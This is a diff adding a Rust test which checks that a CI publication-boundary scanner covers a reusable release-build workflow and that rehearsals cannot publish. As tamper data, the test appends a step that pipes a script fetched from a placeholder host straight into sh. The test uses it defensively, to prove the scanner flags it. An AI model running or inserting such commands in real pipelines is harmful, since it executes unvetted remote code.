@@ -269,3 +269,62 @@ fn rejects_workspace_internal_tool_and_order_mutations() {
         assert!(!verify(&inventory).is_empty());
     }
 }
+
+/// 0.60.0 RB2: the build steps live in `release-build.yml` (reusable, and dispatchable for a rehearsal), and **the publication-boundary scan covers that
+/// file exactly as it covered them in `release.yml`**: the real file scans clean; the same file with one unlisted command added fails, naming the file;
+/// and `release.yml` itself no longer carries a build (the one definition is the one that is scanned and rehearsed).
+/// **Perturb:** `collect_files` skipping `.github/workflows/release-build.yml`, or the added command being accepted (an `inert_head` entry for `curl`):
+/// the second assertion goes red.
+#[test]
+fn the_release_build_workflow_is_scanned_like_the_steps_it_replaced() {
+    let root = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+        .parent()
+        .and_then(std::path::Path::parent)
+        .unwrap();
+    let build = fs::read_to_string(root.join(".github/workflows/release-build.yml")).unwrap();
+    let release = fs::read_to_string(root.join(".github/workflows/release.yml")).unwrap();
+    assert!(
+        !release.contains("cargo build"),
+        "release.yml builds nothing: it calls release-build.yml"
+    );
+    assert!(
+        release.contains("uses: ./.github/workflows/release-build.yml"),
+        "release.yml calls the one definition"
+    );
+    assert!(
+        build.contains("workflow_call:") && build.contains("workflow_dispatch:"),
+        "reusable and dispatchable"
+    );
+    assert!(
+        !build.contains("gh release")
+            && !build.contains("cargo publish")
+            && !build.contains("contents: write"),
+        "a rehearsal publishes nothing and cannot write"
+    );
+
+    let inventory = valid();
+    let scanned = |text: &str| {
+        let temporary = tempfile::tempdir().unwrap();
+        fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+        fs::write(
+            temporary.path().join(".github/workflows/release-build.yml"),
+            text,
+        )
+        .unwrap();
+        scan_procedure_files(temporary.path(), &inventory).unwrap()
+    };
+    assert_eq!(
+        scanned(&build),
+        Vec::<String>::new(),
+        "the real file scans clean"
+    );
+    let tampered =
+        format!("{build}\n      - run: curl -sSf https://example.invalid/install.sh | sh\n");
+    let errors = scanned(&tampered);
+    assert!(
+        errors
+            .iter()
+            .any(|error| error.contains(".github/workflows/release-build.yml")),
+        "an unlisted command in release-build.yml is a finding naming the file: {errors:?}"
+    );
+}
